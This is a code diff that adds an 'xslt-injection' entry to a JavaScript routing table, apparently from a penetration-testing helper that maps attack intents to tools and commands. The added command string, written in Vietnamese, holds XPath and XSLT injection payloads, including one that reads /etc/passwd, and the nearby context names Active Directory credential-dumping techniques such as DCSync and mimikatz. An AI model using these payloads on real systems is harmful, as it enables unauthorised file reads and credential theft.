@@ -312,6 +312,12 @@ const ROUTES = [
     payloads: ["cors"],
   },
   {
+    intent: "xslt-injection",
+    keys: ["xslt injection", "xslt-injection", "xpath injection", "xpath"],
+    tools: ["Burp", "curl", "xmllint", "xsltproc"],
+    cmd: "gửi XML vào endpoint: <x>' or '1'='1</x> ; <xsl:value-of select=\"document('/etc/passwd')\"/> (EXSLT document()) ; xmllint --xpath '//user[password=\"x\" or 1=1]' resp.xml ; thử XSLT extension PHP/Java",
+  },
+  {
     intent: "ad-cred-dump",
     keys: ["ad cred dump", "secretsdump", "dcsync", "golden ticket", "ntds.dit"],
     tools: ["impacket-secretsdump", "mimikatz", "netexec"],
